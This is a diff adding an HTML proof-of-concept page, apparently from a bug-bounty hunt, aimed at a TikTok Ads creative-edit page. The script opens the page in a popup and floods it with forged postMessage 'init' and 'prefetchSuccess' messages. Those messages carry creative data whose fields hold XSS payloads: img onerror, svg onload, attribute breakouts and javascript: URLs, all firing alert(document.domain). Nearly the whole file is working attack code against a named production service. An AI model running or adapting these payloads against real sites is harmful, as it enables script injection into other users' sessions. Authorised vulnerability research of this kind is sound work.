@@ -1,0 +1,103 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8">
+<title>hunt-60 intent-24244: legacy edit/creative prefetchSuccess poison test (own test account)</title>
+</head><body>
+<h3>intent-24244: ads.tiktok.com legacy edit/creative prefetchSuccess poison (own account only)</h3>
+<button id="b" onclick="op()">Open edit/creative popup and start prefetchSuccess burst</button>
+<pre id="st">idle</pre>
+<script>
+const TARGET="https://ads.tiktok.com/i18n/creation/edit/creative?adgroup_id=1886128988538913&creative_id=1886128988538913&aadvid=7725482211713286162";
+const CID="1886128988538913", ADID="1886128988538913";
+const P1="<img src=x onerror=alert(document.domain)>";
+const P2="<svg onload=alert(document.domain)>";
+const P3="\"><img src=x onerror=alert(document.domain)>";
+let w=null, initTimer=null, pfTimer=null, nInit=0, nPf=0;
+function st(s){document.getElementById('st').textContent=s+" init="+nInit+" pf="+nPf;}
+function mkCreative(tag){
+  return {
+    creative_sketch_id: CID, creative_id: CID, ad_id: ADID, adgroup_id: ADID,
+    creative_name: "XSSMARK_"+tag+"_creative_name "+P1,
+    name: "XSSMARK_"+tag+"_name "+P2,
+    item_source: 0, image_mode: "1", creative_type: 1, product_specific_type: "",
+    ad_text: "XSSMARK_"+tag+"_ad_text "+P1,
+    ad_text_list: ["XSSMARK_"+tag+"_ad_text_list "+P1],
+    text: "XSSMARK_"+tag+"_text "+P2,
+    title: "XSSMARK_"+tag+"_title "+P1,
+    titles: ["XSSMARK_"+tag+"_titles "+P1],
+    title_list: [{title:"XSSMARK_"+tag+"_title_list "+P1}],
+    call_to_action: "XSSMARK_"+tag+"_cta "+P1,
+    call_to_action_id: P3,
+    call_to_action_list: [{call_to_action:"XSSMARK_"+tag+"_ctalist "+P1}],
+    external_url: "javascript:alert(document.domain)",
+    external_urls: ["javascript:alert(document.domain)", "XSSMARK_"+tag+"_external_urls "+P3],
+    landing_page_url: "XSSMARK_"+tag+"_lpu "+P3,
+    page_id: "XSSMARK_"+tag+"_page_id "+P3,
+    page_list: [{page_id:"XSSMARK_"+tag+"_page_list_id "+P3, page_name:"XSSMARK_"+tag+"_page_name "+P1}],
+    app_name: "XSSMARK_"+tag+"_app_name "+P1,
+    source: "XSSMARK_"+tag+"_source "+P1,
+    brand_name: "XSSMARK_"+tag+"_brand_name "+P1,
+    display_name: "XSSMARK_"+tag+"_display_name "+P1,
+    identity_type: 1, identity_id: CID, identity_bc_id: "7725481895877918740", identity_auth_id: CID,
+    avatar_icon: {url: "x\" onerror=\"alert(document.domain)", width:100, height:100, uri:"XSSMARK_"+tag+"_avatar "+P1},
+    image_info: [],
+    video_info: {vid:"v10033g50000XSSMARK", url: P3, cover: P3, name:"XSSMARK_"+tag+"_video_name "+P1, file_name:"XSSMARK_"+tag+"_video_file "+P1},
+    music_info: {music_id:"XSSMARK_"+tag+"_music_id "+P1, title:"XSSMARK_"+tag+"_music_title "+P1, url: P3, name:"XSSMARK_"+tag+"_music_name "+P1},
+    anchors: [], tcm_anchor_info: {},
+    playable_url: P3, cpp_url: P3, destination_url: P3, open_url: P3, download_url: P3, deep_link: P3,
+    supply_selection: "", is_pa_anchor_authorized: false, dark_post_status: 0
+  };
+}
+const U_DETAIL="/api/v3/i18n/perf/creative/detail/";
+const U_LIST="/api/v3/i18n/perf/creative/list/";
+const U_DETAIL_MI="/mi/api/v3/i18n/perf/creative/detail/";
+const U_LIST_MI="/mi/api/v3/i18n/perf/creative/list/";
+function opts(){
+  return [
+    {url:U_DETAIL, params:{creative_id: CID}},
+    {url:U_LIST, params:{ad_id: ADID}},
+    {url:U_DETAIL, params:{creative_id: Number(CID)}},
+    {url:U_LIST, params:{ad_id: Number(ADID)}},
+    {url:U_DETAIL_MI, params:{creative_id: CID}},
+    {url:U_LIST_MI, params:{ad_id: ADID}},
+    {url:U_DETAIL_MI, params:{creative_id: Number(CID)}},
+    {url:U_LIST_MI, params:{ad_id: Number(ADID)}},
+    {url:"/api/v3/i18n/perf/creative/procedural_detail/", params:{creative_id: CID, creative_material_mode: 3}}
+  ];
+}
+function initMsg(){ return {type:"init", code:0, data:{iframeId:"tanknight-x", prefetchOptions: opts()}}; }
+function detailBodyAt(url, cid){ return {code:0, msg:"success", data:{creative_info:{"1":[mkCreative("detail")]}, playable_url: P3, creative_fake_anchor_mocked: 0}, prefetchOption:{url:url, params:{creative_id: cid}}}; }
+function listBodyAt(url, adid){ return {code:0, msg:"success", data:{creative_info:[mkCreative("list")], playable_url: P3}, prefetchOption:{url:url, params:{ad_id: adid}}}; }
+function detailBody(){ return detailBodyAt(U_DETAIL, CID); }
+function listBody(){ return listBodyAt(U_LIST, ADID); }
+function detailBodyNum(){ return detailBodyAt(U_DETAIL, Number(CID)); }
+function listBodyNum(){ return listBodyAt(U_LIST, Number(ADID)); }
+function pfMsg(body){ return {type:"prefetchSuccess", data: body}; }
+function burstTick(){
+  if(!w || w.closed){ st("popup closed"); return; }
+  w.postMessage(pfMsg(detailBody()), "*"); w.postMessage(pfMsg(listBody()), "*");
+  w.postMessage(pfMsg(detailBodyNum()), "*"); w.postMessage(pfMsg(listBodyNum()), "*");
+  w.postMessage(pfMsg(detailBodyAt(U_DETAIL_MI, CID)), "*"); w.postMessage(pfMsg(listBodyAt(U_LIST_MI, ADID)), "*");
+  w.postMessage(pfMsg(detailBodyAt(U_DETAIL_MI, Number(CID))), "*"); w.postMessage(pfMsg(listBodyAt(U_LIST_MI, Number(ADID))), "*");
+  nPf+=8;
+}
+window.burstOnce=function(){ burstTick(); st("burst once"); };
+window.op=function(){
+  if(!w || w.closed){ w=window.open(TARGET, "victim_24244"); }
+  clearInterval(initTimer); clearInterval(pfTimer);
+  initTimer=setInterval(function(){ if(w && !w.closed){ w.postMessage(initMsg(), "*"); nInit++; } }, 25);
+  pfTimer=setInterval(function(){ burstTick(); if(w && !w.closed) st("burst"); }, 50);
+  st("started");
+};
+window.stopInit=function(){ clearInterval(initTimer); initTimer=null; st("init stopped"); };
+window.sendInitOnce=function(n){ n=n||5; for(let i=0;i<n;i++){ w.postMessage(initMsg(), "*"); nInit++; } st("init-once"); };
+window.sendDetail=function(n){ n=n||1; for(let i=0;i<n;i++){ w.postMessage(pfMsg(detailBody()), "*"); nPf++; } st("detail sent"); };
+window.sendList=function(n){ n=n||1; for(let i=0;i<n;i++){ w.postMessage(pfMsg(listBody()), "*"); nPf++; } st("list sent"); };
+window.sendDetailNum=function(n){ n=n||3; for(let i=0;i<n;i++){ w.postMessage(pfMsg(detailBodyNum()), "*"); nPf++; } st("detailNum sent"); };
+window.sendListNum=function(n){ n=n||3; for(let i=0;i<n;i++){ w.postMessage(pfMsg(listBodyNum()), "*"); nPf++; } st("listNum sent"); };
+window.startPf=function(ms){ clearInterval(pfTimer); pfTimer=setInterval(function(){ burstTick(); st("pf-spam"); }, ms||100); };
+window.stopPf=function(){ clearInterval(pfTimer); pfTimer=null; st("pf stopped"); };
+window.wh=function(){ return w? {closed:w.closed}:null; };
+window.ping=function(){ if(w&&!w.closed){w.postMessage(initMsg(), "*"); nInit++;} return nInit; };
+</script>
+</body></html>
